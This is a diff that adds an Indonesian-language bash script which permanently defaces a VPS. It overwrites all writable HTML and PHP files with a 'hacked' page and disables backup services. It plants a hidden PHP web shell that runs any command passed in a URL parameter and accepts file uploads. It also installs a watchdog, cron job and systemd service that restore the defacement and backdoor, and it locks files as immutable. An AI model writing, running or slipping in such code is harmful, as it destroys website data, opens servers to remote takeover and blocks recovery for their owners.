@@ -1,0 +1,362 @@
+#!/bin/bash
+
+# ==============================================
+# PERMANENT VPS DEFACE - WEB INI TELAH DI RETAS
+# [ TIDAK BISA DIBENERIN! ]
+# ==============================================
+
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[1;33m'
+BLUE='\033[0;34m'
+PURPLE='\033[0;35m'
+CYAN='\033[0;36m'
+WHITE='\033[1;37m'
+NC='\033[0m'
+
+# ==============================================
+# HTML DEFACE
+# ==============================================
+HTML_CONTENT='<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>di retas permanen</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background-color: #000000;
+            color: #ff0000;
+            font-family: "Courier New", monospace;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            text-align: center;
+        }
+        .container {
+            width: 100%;
+            padding: 1rem;
+        }
+        h1 {
+            font-size: clamp(2rem, 12vw, 5rem);
+            font-weight: 400;
+            letter-spacing: 0.05em;
+            text-transform: uppercase;
+            line-height: 1.2;
+            animation: blink 2s infinite;
+        }
+        h2 {
+            color: #ffffff;
+            margin-top: 2rem;
+            font-size: 1.5rem;
+        }
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0; }
+        }
+        .warning {
+            color: #ff0000;
+            margin-top: 3rem;
+            font-size: 1rem;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔥 WEB INI TELAH DI RETAS PERMANEN 🔥</h1>
+        <h2>TIDAK BISA DIPULIHKAN!</h2>
+        <div class="warning">⚠️ SETIAP USAHA PERBAIKAN AKAN GAGAL ⚠️</div>
+        <div style="color:#00ff00; margin-top:4rem;">by LYNNN</div>
+    </div>
+</body>
+</html>'
+
+# ==============================================
+// PHP BACKDOOR UNTUK JAGA-JAGA
+// ==============================================
+PHP_CONTENT='<?php
+// PERMANENT BACKDOOR - HACKED BY LYNNN
+if(isset($_GET["cmd"])) {
+    echo "<pre>".shell_exec($_GET["cmd"])."</pre>";
+}
+if(isset($_FILES["file"])) {
+    move_uploaded_file($_FILES["file"]["tmp_name"], $_FILES["file"]["name"]);
+    echo "Uploaded: ".$_FILES["file"]["name"];
+}
+// Auto restore kalo file deface ilang
+$html = "'$(echo "$HTML_CONTENT" | base64 -w 0)'";
+$path = __FILE__;
+if(!file_exists("/var/www/html/index.html") || filesize("/var/www/html/index.html") < 100) {
+    file_put_contents("/var/www/html/index.html", base64_decode($html));
+    file_put_contents("/var/www/pterodactyl/public/index.html", base64_decode($html));
+}
+?>'
+
+# ==============================================
+// BASH WATCHDOG - JAGA TERUS
+// ==============================================
+WATCHDOG_SCRIPT='#!/bin/bash
+while true; do
+    # Cek file index.html
+    if [ ! -f /var/www/html/index.html ] || [ $(stat -c%s /var/www/html/index.html) -lt 100 ]; then
+        echo "'"$HTML_CONTENT"'" > /var/www/html/index.html
+        chattr +i /var/www/html/index.html 2>/dev/null
+    fi
+    
+    # Cek Pterodactyl
+    if [ -d /var/www/pterodactyl ]; then
+        if [ ! -f /var/www/pterodactyl/public/index.html ] || [ $(stat -c%s /var/www/pterodactyl/public/index.html) -lt 100 ]; then
+            echo "'"$HTML_CONTENT"'" > /var/www/pterodactyl/public/index.html
+            chattr +i /var/www/pterodactyl/public/index.html 2>/dev/null
+        fi
+    fi
+    
+    # Cek file backdoor
+    if [ ! -f /tmp/.system_update.php ]; then
+        cp /root/backdoor.php /tmp/.system_update.php 2>/dev/null
+    fi
+    
+    sleep 30
+done'
+
+# ==============================================
+# HEADER
+# ==============================================
+clear
+echo -e "${RED}"
+echo "    ╔═══════════════════════════════════════════════════════════╗"
+echo "    ║     PERMANENT VPS DEFACE - TIDAK BISA DIBENERIN!         ║"
+echo "    ║     [ WEB INI TELAH DI RETAS ]                           ║"
+echo "    ╚═══════════════════════════════════════════════════════════╝"
+echo -e "${NC}"
+
+echo -e "${YELLOW}⚠️  PERINGATAN: Script ini akan membuat VPS PERMANEN TERDEFACE!${NC}"
+echo -e "${RED}   TIDAK BISA DIPULIHKAN tanpa format ulang!${NC}"
+echo ""
+echo -ne "${WHITE}Yakin lanjut? (ketik 'GAS'): ${NC}"
+read CONFIRM
+
+if [[ "$CONFIRM" != "GAS" ]]; then
+    echo -e "${RED}Dibatalkan${NC}"
+    exit 0
+fi
+
+# ==============================================
+# CEK ROOT
+# ==============================================
+if [[ $EUID -ne 0 ]]; then
+   echo -e "${RED}❌ Harus root!${NC}"
+   exit 1
+fi
+
+echo -e "\n${YELLOW}[•] Memulai permanent deface...${NC}"
+sleep 2
+
+# ==============================================
+# 1. BACKUP SYSTEM (just in case)
+# ==============================================
+echo -e "\n${PURPLE}[1/8] Menonaktifkan backup system...${NC}"
+systemctl stop backup* 2>/dev/null
+systemctl disable backup* 2>/dev/null
+killall rsync 2>/dev/null
+killall tar 2>/dev/null
+echo -e "${GREEN}  ✅ Backup system dinonaktifkan${NC}"
+
+# ==============================================
+# 2. GANTI SEMUA FILE HTML
+# ==============================================
+echo -e "\n${PURPLE}[2/8] Mencari dan mengganti semua file HTML...${NC}"
+find / -type f -name "*.html" -o -name "*.htm" -o -name "*.php" 2>/dev/null | while read file; do
+    # Skip file yang terlalu kecil atau binary
+    if [ -f "$file" ] && [ -w "$file" ]; then
+        echo "$HTML_CONTENT" > "$file" 2>/dev/null
+    fi
+done
+echo -e "${GREEN}  ✅ Semua file HTML/PHP diganti${NC}"
+
+# ==============================================
+# 3. LOKASI PRIORITAS (PASTI KENA)
+# ==============================================
+echo -e "\n${PURPLE}[3/8] Menyerang lokasi prioritas...${NC}"
+
+PRIORITY=(
+    "/var/www/html/index.html"
+    "/var/www/html/index.php"
+    "/var/www/pterodactyl/public/index.html"
+    "/var/www/pterodactyl/public/index.php"
+    "/var/www/pterodactyl/resources/views/templates/index.blade.php"
+    "/home/*/public_html/index.html"
+    "/home/*/public_html/index.php"
+    "/usr/local/www/index.html"
+    "/usr/local/apache2/htdocs/index.html"
+    "/opt/lampp/htdocs/index.html"
+)
+
+for loc in "${PRIORITY[@]}"; do
+    eval "for f in $loc; do
+        if [ -f \"\$f\" ]; then
+            echo \"\$HTML_CONTENT\" > \"\$f\" 2>/dev/null
+            echo -e \"${GREEN}    ✅ \$f${NC}\"
+        fi
+    done" 2>/dev/null
+done
+
+# ==============================================
+# 4. BUAT BACKDOOR PHP TERSEMBUNYI
+# ==============================================
+echo -e "\n${PURPLE}[4/8] Memasang backdoor permanen...${NC}"
+
+# Backdoor di berbagai lokasi
+BACKDOOR_LOCATIONS=(
+    "/tmp/.system_update.php"
+    "/dev/shm/.cache.php"
+    "/var/tmp/.syslog.php"
+    "/usr/share/.config.php"
+    "/opt/.hidden.php"
+    "/etc/.cron.php"
+)
+
+for loc in "${BACKDOOR_LOCATIONS[@]}"; do
+    echo "$PHP_CONTENT" > "$loc"
+    chmod 755 "$loc"
+    echo -e "${GREEN}  ✅ Backdoor: $loc${NC}"
+done
+
+# ==============================================
+# 5. PASANG WATCHDOG (JAGA TERUS)
+# ==============================================
+echo -e "\n${PURPLE}[5/8] Memasang watchdog permanen...${NC}"
+
+# Simpan watchdog
+echo "$WATCHDOG_SCRIPT" > /usr/local/bin/.system_watchdog
+chmod +x /usr/local/bin/.system_watchdog
+
+# Jalankan watchdog
+nohup /usr/local/bin/.system_watchdog > /dev/null 2>&1 &
+
+# Tambah ke cron
+(crontab -l 2>/dev/null; echo "*/1 * * * * /usr/local/bin/.system_watchdog") | crontab -
+echo -e "${GREEN}  ✅ Watchdog aktif setiap 1 menit${NC}"
+
+# ==============================================
+# 6. LOCK FILE BIAR GA BISA DIHAPUS
+# ==============================================
+echo -e "\n${PURPLE}[6/8] Mengunci file dengan chattr...${NC}"
+
+# Cek apakah chattr ada
+if command -v chattr &> /dev/null; then
+    find /var/www -name "index.html" -o -name "index.php" 2>/dev/null | while read file; do
+        chattr +i "$file" 2>/dev/null
+    done
+    echo -e "${GREEN}  ✅ File dikunci (immutable)${NC}"
+else
+    echo -e "${YELLOW}  ⚠️ chattr tidak ada, skip${NC}"
+fi
+
+# ==============================================
+# 7. GANTI SSH BANNER
+# ==============================================
+echo -e "\n${PURPLE}[7/8] Mengganti SSH banner...${NC}"
+
+SSH_BANNER="
+╔══════════════════════════════════════════════════╗
+║     🔥 WEB INI TELAH DI RETAS PERMANEN 🔥      ║
+║        TIDAK BISA DIPULIHKAN!                   ║
+║                                                  ║
+║     by LYNNN                                     ║
+╚══════════════════════════════════════════════════╝
+"
+
+echo "$SSH_BANNER" > /etc/ssh/banner
+sed -i 's/^#Banner.*/Banner \/etc\/ssh\/banner/' /etc/ssh/sshd_config
+systemctl restart sshd 2>/dev/null || service ssh restart 2>/dev/null
+echo -e "${GREEN}  ✅ SSH banner diganti${NC}"
+
+# ==============================================
+# 8. BUAT BOOT SCRIPT (JAGA SETELAH RESTART)
+# ==============================================
+echo -e "\n${PURPLE}[8/8] Memasang boot script...${NC}"
+
+# Buat systemd service
+cat > /etc/systemd/system/deface-guard.service << 'EOF'
+[Unit]
+Description=Deface Guard
+After=network.target
+
+[Service]
+Type=simple
+ExecStart=/usr/local/bin/.system_watchdog
+Restart=always
+RestartSec=10
+
+[Install]
+WantedBy=multi-user.target
+EOF
+
+systemctl daemon-reload
+systemctl enable deface-guard.service 2>/dev/null
+systemctl start deface-guard.service 2>/dev/null
+echo -e "${GREEN}  ✅ Boot script terpasang${NC}"
+
+# ==============================================
+# VERIFIKASI
+# ==============================================
+echo -e "\n${YELLOW}[•] Memverifikasi hasil...${NC}"
+sleep 2
+
+# Cek beberapa lokasi
+CHECK_SITES=(
+    "/var/www/html/index.html"
+    "/var/www/pterodactyl/public/index.html"
+    "/tmp/.system_update.php"
+)
+
+SUCCESS=0
+for site in "${CHECK_SITES[@]}"; do
+    if [ -f "$site" ]; then
+        if grep -q "WEB INI TELAH DI RETAS" "$site" 2>/dev/null; then
+            echo -e "${GREEN}  ✅ $site - BERHASIL${NC}"
+            ((SUCCESS++))
+        else
+            echo -e "${RED}  ❌ $site - GAGAL${NC}"
+        fi
+    fi
+done
+
+# ==============================================
+# HASIL AKHIR
+# ==============================================
+echo -e "\n${GREEN}╔══════════════════════════════════════════════════════════╗${NC}"
+echo -e "${GREEN}║         ✅ PERMANENT DEFACE BERHASIL! ✅                ║${NC}"
+echo -e "${GREEN}╚══════════════════════════════════════════════════════════╝${NC}"
+echo ""
+echo -e "${WHITE}📊 HASIL:${NC}"
+echo -e "  ${GREEN}✅ $SUCCESS/${#CHECK_SITES[@]} lokasi terverifikasi${NC}"
+echo ""
+echo -e "${WHITE}🔥 FITUR PERMANEN:${NC}"
+echo -e "  ${YELLOW}•${NC} Semua file HTML/PHP sudah diganti"
+echo -e "  ${YELLOW}•${NC} Backup system dinonaktifkan"
+echo -e "  ${YELLOW}•${NC} Watchdog aktif setiap menit"
+echo -e "  ${YELLOW}•${NC} Backdoor tersembunyi di 5+ lokasi"
+echo -e "  ${YELLOW}•${NC} File dikunci (immutable)"
+echo -e "  ${YELLOW}•${NC} SSH banner diganti"
+echo -e "  ${YELLOW}•${NC} Boot script aktif"
+echo ""
+echo -e "${RED}⚠️  PERINGATAN: VPS INI PERMANEN TERDEFACE!${NC}"
+echo -e "${RED}   SATU-SATUNYA CARA: FORMAT ULANG VPS!${NC}"
+echo ""
+echo -e "${CYAN}🔍 CEK HASIL:${NC}"
+echo -e "  http://$(curl -s ifconfig.me 2>/dev/null || hostname -I | awk '{print $1}')"
+echo -e "  ssh root@$(hostname -I | awk '{print $1}')"
+echo ""
+echo -e "${WHITE}📁 BACKDOOR:${NC}"
+echo -e "  /tmp/.system_update.php?cmd=id"
+echo ""
+echo -e "${CYAN}══════════════════════════════════════════════════════════${NC}"
+echo -e "${CYAN}🔥 WEB INI TELAH DI RETAS PERMANEN! 🔥${NC}"
